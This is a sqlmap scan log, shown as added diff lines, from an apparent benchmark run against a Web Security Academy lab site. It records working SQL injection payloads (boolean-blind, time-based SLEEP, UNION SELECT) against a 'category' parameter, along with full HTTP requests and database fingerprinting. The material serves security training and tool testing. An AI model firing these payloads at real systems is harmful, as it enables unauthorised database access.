+[12:42:08] [DEBUG] skipping test 'Generic UNION query (random number) - 1 to 20 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'Generic UNION query (NULL) - 21 to 40 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'Generic UNION query (random number) - 21 to 40 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'Generic UNION query (NULL) - 41 to 60 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'Generic UNION query (random number) - 41 to 60 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'Generic UNION query (NULL) - 61 to 80 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'Generic UNION query (random number) - 61 to 80 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'Generic UNION query (NULL) - 81 to 100 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'Generic UNION query (random number) - 81 to 100 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'MySQL UNION query (NULL) - 1 to 20 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'MySQL UNION query (random number) - 1 to 20 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'MySQL UNION query (NULL) - 21 to 40 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'MySQL UNION query (random number) - 21 to 40 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'MySQL UNION query (NULL) - 41 to 60 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'MySQL UNION query (random number) - 41 to 60 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'MySQL UNION query (NULL) - 61 to 80 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'MySQL UNION query (random number) - 61 to 80 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'MySQL UNION query (NULL) - 81 to 100 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] skipping test 'MySQL UNION query (random number) - 81 to 100 columns' because the payload for UNION query has already been identified
+[12:42:08] [DEBUG] checking for parameter length constraining mechanisms
+[12:42:08] [PAYLOAD] Gifts' UNION ALL SELECT NULL,CONCAT(0x717a767a71,(CASE WHEN (9299=                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                9299) THEN 1 ELSE 0 END),0x71786b7071)-- -
+[12:42:08] [TRAFFIC OUT] HTTP request [#117]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2CCONCAT%280x717a767a71%2C%28CASE%20WHEN%20%289299%3D%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%209299%29%20THEN%201%20ELSE%200%20END%29%2C0x71786b7071%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:42:08] [DEBUG] performed 1 query in 0.83 seconds
+[12:42:08] [DEBUG] checking for filtered characters
+GET parameter 'category' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+[12:42:08] [DEBUG] used the default behavior, running in batch mode
+sqlmap identified the following injection point(s) with a total of 112 HTTP(s) requests:
+---
+Parameter: category (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause (subquery - comment)
+    Payload: category=Gifts' AND 9796=(SELECT (CASE WHEN (9796=9796) THEN 9796 ELSE (SELECT 4746 UNION SELECT 7519) END))-- pFMw
+    Vector: AND [RANDNUM]=(SELECT (CASE WHEN ([INFERENCE]) THEN [RANDNUM] ELSE (SELECT [RANDNUM1] UNION SELECT [RANDNUM2]) END))[GENERIC_SQL_COMMENT]
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: category=Gifts' AND (SELECT 1572 FROM (SELECT(!SLEEP(5)))cizV)-- oXAW
+    Vector: AND (SELECT [RANDNUM] FROM (SELECT(!SLEEP([SLEEPTIME]-(IF([INFERENCE],0,[SLEEPTIME])))))[RANDSTR])
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 2 columns
+    Payload: category=Gifts' UNION ALL SELECT NULL,CONCAT(0x717a767a71,0x574d544b69796f434371697357497a714d6d4c584c4c4f624f77656b4179466a5145444d50726350,0x71786b7071)-- -
+    Vector:  UNION ALL SELECT NULL,[QUERY]-- -
+---
+do you want to exploit this SQL injection? [Y/n] Y
+[12:42:08] [DEBUG] used the default behavior, running in batch mode
+[12:42:08] [INFO] the back-end DBMS is MySQL
+[12:42:08] [PAYLOAD] Gifts' UNION ALL SELECT NULL,CONCAT(0x717a767a71,(CASE WHEN (VERSION() LIKE 0x254d61726961444225) THEN 1 ELSE 0 END),0x71786b7071)-- -
+[12:42:08] [TRAFFIC OUT] HTTP request [#118]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2CCONCAT%280x717a767a71%2C%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%200x254d61726961444225%29%20THEN%201%20ELSE%200%20END%29%2C0x71786b7071%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:42:09] [DEBUG] performed 1 query in 0.62 seconds
+[12:42:09] [PAYLOAD] Gifts' UNION ALL SELECT NULL,CONCAT(0x717a767a71,(CASE WHEN (VERSION() LIKE 0x255469444225) THEN 1 ELSE 0 END),0x71786b7071)-- -
+[12:42:09] [TRAFFIC OUT] HTTP request [#119]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2CCONCAT%280x717a767a71%2C%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%200x255469444225%29%20THEN%201%20ELSE%200%20END%29%2C0x71786b7071%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:42:10] [DEBUG] performed 1 query in 0.62 seconds
+[12:42:10] [PAYLOAD] Gifts' UNION ALL SELECT NULL,CONCAT(0x717a767a71,(CASE WHEN (@@VERSION_COMMENT LIKE 0x256472697a7a6c6525) THEN 1 ELSE 0 END),0x71786b7071)-- -
+[12:42:10] [TRAFFIC OUT] HTTP request [#120]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2CCONCAT%280x717a767a71%2C%28CASE%20WHEN%20%28%40%40VERSION_COMMENT%20LIKE%200x256472697a7a6c6525%29%20THEN%201%20ELSE%200%20END%29%2C0x71786b7071%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:42:10] [DEBUG] performed 1 query in 0.62 seconds
+[12:42:10] [PAYLOAD] Gifts' UNION ALL SELECT NULL,CONCAT(0x717a767a71,(CASE WHEN (@@VERSION_COMMENT LIKE 0x25506572636f6e6125) THEN 1 ELSE 0 END),0x71786b7071)-- -
+[12:42:10] [TRAFFIC OUT] HTTP request [#121]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2CCONCAT%280x717a767a71%2C%28CASE%20WHEN%20%28%40%40VERSION_COMMENT%20LIKE%200x25506572636f6e6125%29%20THEN%201%20ELSE%200%20END%29%2C0x71786b7071%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:42:11] [DEBUG] performed 1 query in 0.63 seconds
+[12:42:11] [PAYLOAD] Gifts' UNION ALL SELECT NULL,CONCAT(0x717a767a71,(CASE WHEN (@@VERSION_COMMENT LIKE 0x25446f72697325) THEN 1 ELSE 0 END),0x71786b7071)-- -
+[12:42:11] [TRAFFIC OUT] HTTP request [#122]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2CCONCAT%280x717a767a71%2C%28CASE%20WHEN%20%28%40%40VERSION_COMMENT%20LIKE%200x25446f72697325%29%20THEN%201%20ELSE%200%20END%29%2C0x71786b7071%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:42:12] [DEBUG] performed 1 query in 0.62 seconds
+[12:42:12] [PAYLOAD] Gifts' UNION ALL SELECT NULL,CONCAT(0x717a767a71,(CASE WHEN (@@VERSION_COMMENT LIKE 0x2553746172526f636b7325) THEN 1 ELSE 0 END),0x71786b7071)-- -
+[12:42:12] [TRAFFIC OUT] HTTP request [#123]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2CCONCAT%280x717a767a71%2C%28CASE%20WHEN%20%28%40%40VERSION_COMMENT%20LIKE%200x2553746172526f636b7325%29%20THEN%201%20ELSE%200%20END%29%2C0x71786b7071%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:42:13] [DEBUG] performed 1 query in 1.84 seconds
+[12:42:13] [PAYLOAD] Gifts' UNION ALL SELECT NULL,CONCAT(0x717a767a71,(CASE WHEN (AURORA_VERSION() LIKE 0x25) THEN 1 ELSE 0 END),0x71786b7071)-- -
+[12:42:13] [TRAFFIC OUT] HTTP request [#124]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2CCONCAT%280x717a767a71%2C%28CASE%20WHEN%20%28AURORA_VERSION%28%29%20LIKE%200x25%29%20THEN%201%20ELSE%200%20END%29%2C0x71786b7071%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:42:55] [DEBUG] SSL connection error occurred for 'PROTOCOL_TLSv1_2' ('ConnectionRefusedError: Connection refused')
+[12:43:11] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:43:11] [DEBUG] turning off NATIONAL CHARACTER casting
+[12:43:11] [PAYLOAD] Gifts' UNION ALL SELECT NULL,CONCAT(0x717a767a71,(CASE WHEN (AURORA_VERSION() LIKE 0x25) THEN 1 ELSE 0 END),0x71786b7071)-- -
+[12:43:12] [TRAFFIC OUT] HTTP request [#125]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2CCONCAT%280x717a767a71%2C%28CASE%20WHEN%20%28AURORA_VERSION%28%29%20LIKE%200x25%29%20THEN%201%20ELSE%200%20END%29%2C0x71786b7071%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:43:12] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:43:12] [DEBUG] performed 2 queries in 59.00 seconds
+[12:43:12] [PAYLOAD] Gifts' UNION ALL SELECT NULL,CONCAT(0x717a767a71,(CASE WHEN (8796=CONVERT(8796 USING utf8mb4)) THEN 1 ELSE 0 END),0x71786b7071)-- -
+[12:43:12] [TRAFFIC OUT] HTTP request [#126]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2CCONCAT%280x717a767a71%2C%28CASE%20WHEN%20%288796%3DCONVERT%288796%20USING%20utf8mb4%29%29%20THEN%201%20ELSE%200%20END%29%2C0x71786b7071%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:43:13] [DEBUG] performed 1 query in 0.84 seconds
+back-end DBMS: MySQL >= 5.0.12
+[12:43:13] [WARNING] HTTP error codes detected during run:
+500 (Internal Server Error) - 65 times
+[12:43:13] [INFO] you can find results of scanning in multiple targets mode inside the CSV file '/home/sqlmap-bench/.local/share/sqlmap/output/results-11182026_1232pm.csv'
+
+[*] ending @ 12:43:13 /2026-11-18/
+
